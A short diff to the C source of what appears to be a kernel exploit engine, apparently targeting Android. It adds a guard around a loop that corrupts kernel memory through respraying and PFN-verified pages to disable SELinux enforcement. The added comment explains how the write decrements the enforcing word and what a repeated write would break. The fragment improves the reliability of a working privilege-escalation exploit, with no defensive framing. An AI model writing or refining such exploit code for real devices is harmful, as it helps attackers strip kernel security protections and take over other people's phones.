@@ -1825,8 +1825,21 @@ int uar466_engine_main(int argc, char **argv)
 					fflush(stderr);
 				}
 
-				/* --- SELinux write: only on a PFN-verified page --- */
-				for (;;) {
+				/*
+				 * --- SELinux write: only on a PFN-verified page ---
+				 * The write subtracts 1 from the 32-bit word holding
+				 * enforcing at byte 0.  If enforcement is already 0,
+				 * subtracting again borrows into checkreqprot and
+				 * clears selinux_state.initialized, which breaks
+				 * getpeercon()/property access and leaves adb reboot
+				 * unable to set sys.powerctl.  Skip when permissive.
+				 */
+				if (read_selinux_enforce() == 0) {
+					selinux_ok = 1;
+					fprintf(stderr,
+						"[O] selinux already permissive; skipping write\n");
+					fflush(stderr);
+				} else for (;;) {
 					int pg_i = -1;
 					int self_tries = 0;
 					if (resprays > 240)
